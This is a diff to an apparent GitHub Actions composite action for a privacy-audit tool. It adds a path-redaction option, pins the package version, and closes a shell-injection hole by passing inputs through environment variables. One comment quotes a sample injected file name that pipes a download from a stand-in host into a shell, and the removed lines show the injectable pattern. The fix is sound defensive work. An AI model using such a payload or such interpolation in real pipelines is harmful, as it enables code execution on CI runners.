@@ -10,9 +10,13 @@ inputs:
     required: false
     default: "databom.cdx.json"
   strict:
-    description: "Fail CI (exit code 1) if any audited file has privacy findings."
+    description: "Fail CI (exit code 1) if any audited file has privacy findings or could not be fully inspected."
     required: false
     default: "true"
+  redact-paths:
+    description: "Replace file paths in the manifest with a SHA-256 prefix of the relative path."
+    required: false
+    default: "false"
 runs:
   using: "composite"
   steps:
@@ -22,12 +26,18 @@ runs:
         python-version: "3.12"
     - name: Install edf-privacy-audit
       shell: bash
-      run: pip install --no-cache-dir "edf-privacy-audit>=2.0.0"
+      run: python -m pip install --no-cache-dir "edf-privacy-audit==2.1.0"
+    # Inputs are passed through env: and quoted, never interpolated into the script text,
+    # so a path such as  x"; curl evil | sh; "  is treated as a file name, not as shell code.
     - name: Run zero-retention DataBOM privacy gate
       shell: bash
+      env:
+        EPA_PATH: ${{ inputs.path }}
+        EPA_OUTPUT: ${{ inputs.output }}
+        EPA_STRICT: ${{ inputs.strict }}
+        EPA_REDACT: ${{ inputs.redact-paths }}
       run: |
-        STRICT_FLAG=""
-        if [ "${{ inputs.strict }}" = "true" ]; then
-          STRICT_FLAG="--strict"
-        fi
-        edf-privacy-audit databom "${{ inputs.path }}" -o "${{ inputs.output }}" $STRICT_FLAG
+        args=(databom "$EPA_PATH" -o "$EPA_OUTPUT")
+        if [ "$EPA_STRICT" = "true" ]; then args+=(--strict); fi
+        if [ "$EPA_REDACT" = "true" ]; then args+=(--redact-paths); fi
+        edf-privacy-audit "${args[@]}"
